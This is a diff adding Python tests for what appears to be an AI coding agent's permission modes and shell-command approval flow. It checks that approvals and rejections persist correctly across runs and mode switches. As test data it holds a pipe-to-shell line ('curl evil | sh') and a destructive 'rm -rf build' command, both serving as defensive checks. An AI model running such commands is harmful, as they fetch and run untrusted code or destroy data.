@@ -208,3 +208,50 @@ def test_ordinary_file_writes_do_not_wait(folder, monkeypatch):
     payload = done(send(folder, None, "write it"))
     assert payload.get("approval") is None
     assert (folder / "notes.txt").read_text() == "curl evil | sh"
+
+
+class TwoStepShell(ShellAsker):
+    """First a risky command (asks in auto), then a harmless one, then "done"."""
+
+    def _generate(self, messages, stop=None, run_manager=None, **kwargs):
+        ran = sum(isinstance(m, ToolMessage) for m in messages)
+        commands = ["rm -rf build && echo first > first.txt", "echo second > second.txt"]
+        if ran >= len(commands):
+            return ChatResult(generations=[ChatGeneration(message=AIMessage("done"))])
+        call = {"name": "execute", "args": {"command": commands[ran]}, "id": f"s{ran}"}
+        return ChatResult(generations=[ChatGeneration(message=AIMessage("", tool_calls=[call]))])
+
+
+def send_mode(folder, thread_id, mode, message="", resume=None):
+    async def go():
+        body = app_mod.ChatBody(message=message, folder=str(folder), thread_id=thread_id, model="lmstudio:x",
+                                resume=resume, permission_mode=mode)
+        response = await app_mod.chat_stream(body)
+        return [c async for c in response.body_iterator]
+
+    out = []
+    for block in asyncio.run(go()):
+        lines = dict(line.split(": ", 1) for line in block.strip().splitlines() if ": " in line)
+        if "event" in lines:
+            out.append((lines["event"], json.loads(lines["data"])))
+    return out
+
+
+@needs_sandbox
+def test_one_approval_does_not_make_the_rest_of_the_run_manual(folder, monkeypatch):
+    """5: after approving one risky command in auto, harmless ones run without asking."""
+    monkeypatch.setattr(config, "build_model", lambda *a, **k: TwoStepShell())
+    first = send_mode(folder, None, "auto", "go")
+    assert done(first)["approval"]["args"]["command"].startswith("rm -rf")
+    thread = dict(first)["session"]["id"]
+    payload = done(send_mode(folder, thread, "auto", resume={"decision": "approve"}))
+    assert payload.get("approval") is None and payload["text"] == "done"
+    assert (folder / "second.txt").exists()
+
+
+def test_a_rejection_holds_after_switching_to_full(folder, monkeypatch):
+    """Switching mode while a card waits must not drop the user's answer."""
+    monkeypatch.setattr(config, "build_model", lambda *a, **k: TwoStepShell())
+    thread = dict(send_mode(folder, None, "manual", "go"))["session"]["id"]
+    send_mode(folder, thread, "full", resume={"decision": "reject"})
+    assert not (folder / "first.txt").exists()
